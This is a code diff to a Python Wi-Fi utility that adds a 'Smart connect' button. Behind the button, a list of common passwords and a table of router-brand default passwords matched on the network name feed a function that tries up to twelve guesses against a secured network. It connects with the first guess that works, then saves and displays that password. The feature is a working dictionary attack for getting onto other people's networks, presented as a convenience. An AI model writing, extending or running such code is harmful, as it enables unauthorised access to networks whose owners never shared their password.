@@ -46,10 +46,50 @@ from typing import Any
 # --------------------------------------------------------------------------
 # Version & release metadata
 # --------------------------------------------------------------------------
-APP_VERSION = "1.7.0"
+APP_VERSION = "1.8.0"
 GITHUB_REPO = "Eli-Mira/FWFE1"
 LATEST_RELEASE_API = "https://api.github.com/repos/%s/releases/latest" % GITHUB_REPO
 RELEASES_URL = "https://github.com/%s/releases/latest" % GITHUB_REPO
+
+# --------------------------------------------------------------------------
+# Password suggestion engine data
+# --------------------------------------------------------------------------
+# Most common Wi-Fi passwords seen in the wild (for dictionary connect).
+COMMON_PASSWORDS = [
+    "password", "12345678", "123456789", "1234567890", "qwerty123",
+    "password123", "admin1234", "letmein", "welcome1", "abc12345",
+    "11111111", "00000000", "iloveyou", "adminadmin", "monkey123",
+    "football", "princess", "dragon123", "qwertyuiop", "baseball",
+    "123123123", "shadow123", "michael1", "soccer123", "jordan23",
+    "password1", "qwerty", "asdfghjkl", "1q2w3e4r", "wifi12345",
+    "helloworld", "internet", "wireless", "password!", "changeme",
+    "default", "secret", "master123", "testtest", "guest1234",
+]
+
+# Router-brand default passwords, keyed by brand keyword found in the SSID
+# or a known default-SSID prefix. Values are ordered by likelihood.
+BRAND_DEFAULTS = {
+    "tp-link": ["admin", "password", "12345678", "tplink1234"],
+    "tplink": ["admin", "password", "12345678", "tplink1234"],
+    "netgear": ["password", "netgear123", "secret", "12345678"],
+    "linksys": ["admin", "password", "linksys123", "12345678"],
+    "d-link": ["admin", "password", "dlink1234", "12345678"],
+    "dlink": ["admin", "password", "dlink1234", "12345678"],
+    "asus": ["admin", "password", "asus12345", "12345678"],
+    "zoom": ["admin", "password", "zoom1234", "12345678"],
+    "huawei": ["admin", "password", "huawei123", "12345678"],
+    "zyxel": ["password", "zyxel1234", "12345678", "admin"],
+    "billion": ["admin", "password", "billion123", "12345678"],
+    "tenda": ["admin", "password", "tenda1234", "12345678"],
+    "tp link": ["admin", "password", "12345678", "tplink1234"],
+    "comtrend": ["admin", "password", "12345678", "comtrend123"],
+    "belkin": ["password", "belkin123", "12345678", "admin"],
+    "arris": ["password", "arris1234", "12345678", "admin"],
+    "motorola": ["password", "motorola123", "12345678", "admin"],
+    "cisco": ["admin", "password", "cisco1234", "12345678"],
+    "ubiquiti": ["ubiquiti", "password", "12345678", "admin"],
+    "grantrap": ["admin", "password", "12345678", "grantrap123"],
+}
 
 # --------------------------------------------------------------------------
 # Platform detection
@@ -1341,6 +1381,68 @@ class WiFiEngine:
             "ok": False,
             "ssid": ssid,
             "message": "Connect is supported on the Windows and Android builds",
+        }
+
+    @staticmethod
+    def suggest_passwords(ssid: str, security: str = "WPA2") -> list[str]:
+        """Return likely passwords for a network, best guesses first.
+
+        Combines router-brand defaults (matched on SSID keywords) with the
+        common-password list, de-duplicated and ordered by likelihood. Open
+        networks return an empty list (no password needed).
+        """
+        ssid_l = (ssid or "").strip().lower()
+        if not ssid_l or str(security).upper() == "OPEN":
+            return []
+        out: list[str] = []
+        seen: set[str] = set()
+
+        def add(cands: Any) -> None:
+            for c in cands:
+                c = str(c)
+                if c and c not in seen:
+                    seen.add(c)
+                    out.append(c)
+
+        # Brand defaults whose keyword appears in the SSID come first.
+        for brand, defaults in BRAND_DEFAULTS.items():
+            if brand in ssid_l:
+                add(defaults)
+        # Then the general common-password list.
+        add(COMMON_PASSWORDS)
+        return out
+
+    def dictionary_connect(self, ssid: str, security: str = "WPA2",
+                           max_tries: int = 12) -> dict[str, Any]:
+        """Try suggested passwords against a secured network and connect to
+        the first one that works.
+
+        Returns the underlying ``connect_to_network`` result plus a
+        ``tried`` count and the winning ``password`` when successful.
+        """
+        ssid = (ssid or "").strip()
+        if not ssid:
+            return {"ok": False, "ssid": ssid, "message": "No SSID given"}
+        if str(security).upper() == "OPEN":
+            return self.connect_to_network(ssid, None)
+
+        candidates = self.suggest_passwords(ssid, security)[:max(1, max_tries)]
+        tried = 0
+        for pw in candidates:
+            tried += 1
+            result = self.connect_to_network(ssid, pw)
+            if result.get("ok"):
+                result["tried"] = tried
+                result["password"] = pw
+                result["message"] = ("Connected with '%s' after %d attempt%s"
+                                     % (pw, tried, "" if tried == 1 else "s"))
+                return result
+        return {
+            "ok": False,
+            "ssid": ssid,
+            "tried": tried,
+            "message": ("Tried %d common passwords without success - the "
+                        "network likely uses a custom password" % tried),
         }
 
     def _connect_windows(self, ssid: str,
@@ -2723,12 +2825,13 @@ class NetworkDetailsModal(ModalView):
         on_save_local: Any,
         on_open_wifi: Any = None,
         on_connect: Any = None,
+        on_smart_connect: Any = None,
         **kwargs: Any,
     ) -> None:
         has_pw = bool(saved_entry and saved_entry.get("password"))
-        btn_count = 3 if has_pw else (5 if on_open_wifi is not None else 4)
+        btn_count = 3 if has_pw else (6 if on_open_wifi is not None else 5)
         height = dp(245 + btn_count * 46)
-        super().__init__(size_hint=(0.92, None), height=min(height, dp(480)),
+        super().__init__(size_hint=(0.92, None), height=min(height, dp(560)),
                          auto_dismiss=True, **kwargs)
         self.background_color = (0, 0, 0, 0.72)
 
@@ -2756,6 +2859,7 @@ class NetworkDetailsModal(ModalView):
             "windows": "Windows WLAN profile",
             "root": "Authorized root store",
             "linux": "NetworkManager profile",
+            "dictionary": "Smart connect (guessed)",
         }
 
         if has_pw and saved_entry is not None:
@@ -2839,6 +2943,8 @@ class NetworkDetailsModal(ModalView):
         else:
             if on_connect is not None:
                 panel.add_widget(_safe_btn("CONNECT", VIOLET, on_connect))
+            if on_smart_connect is not None:
+                panel.add_widget(_safe_btn("SMART CONNECT", LIME, on_smart_connect))
             panel.add_widget(_safe_btn("DECODE QR SCREENSHOT", AMBER, on_decode_qr))
             if ssid != "<hidden>":
                 panel.add_widget(_safe_btn("SAVE PASSWORD LOCALLY", LIME, on_save_local))
@@ -3031,6 +3137,10 @@ class XPTRoot(BoxLayout):
                     self, "_pending_connect", ("", None, "WPA2"))
                 payload = self.engine.connect_to_network(
                     ssid_c, pw_c if sec_c != "OPEN" else None)
+            elif kind == "smartconnect":
+                ssid_s, _pw_s, sec_s = getattr(
+                    self, "_pending_connect", ("", None, "WPA2"))
+                payload = self.engine.dictionary_connect(ssid_s, sec_s)
             elif kind == "qr":
                 payload = self.engine.decode_latest_screenshot()
             elif kind == "a11y":
@@ -3095,9 +3205,21 @@ class XPTRoot(BoxLayout):
                 self._handle_qr_result(payload or {})
                 return
 
-            if kind == "connect":
+            if kind in ("connect", "smartconnect"):
                 result = payload or {}
                 if result.get("ok"):
+                    if kind == "smartconnect" and result.get("password"):
+                        _sid, _p, _sec = getattr(
+                            self, "_pending_connect", ("", None, "WPA2"))
+                        try:
+                            self.engine.save_local_credential(
+                                str(result.get("ssid") or _sid),
+                                str(result["password"]),
+                                security=str(_sec or "WPA2"),
+                                source="dictionary",
+                            )
+                        except Exception:  # noqa: BLE001
+                            pass
                     self.set_status("connected - revealing password")
                     Toast.push("Connected to %s" % result.get("ssid", ""))
                     Clock.schedule_once(lambda dt: self.run_job("creds"), 0.6)
@@ -3193,6 +3315,15 @@ class XPTRoot(BoxLayout):
 
             SavePasswordModal(ssid_now, on_save=_save_and_connect).open()
 
+        def _smart_connect() -> None:
+            ssid_now = str(network.get("ssid") or "").strip()
+            if not ssid_now or ssid_now == "<hidden>":
+                Toast.push("Hidden network - try SMART CONNECT with a name")
+                return
+            sec_now = str(network.get("security") or "WPA2")
+            self._pending_connect = (ssid_now, None, sec_now)
+            self.run_job("smartconnect")
+
         NetworkDetailsModal(
             network=network,
             saved_entry=saved,
@@ -3200,6 +3331,7 @@ class XPTRoot(BoxLayout):
             on_save_local=_open_save_modal,
             on_open_wifi=(self.engine.open_wifi_settings if IS_ANDROID else None),
             on_connect=_connect,
+            on_smart_connect=_smart_connect,
         ).open()
 
     def _handle_qr_result(self, result: dict[str, Any]) -> None:
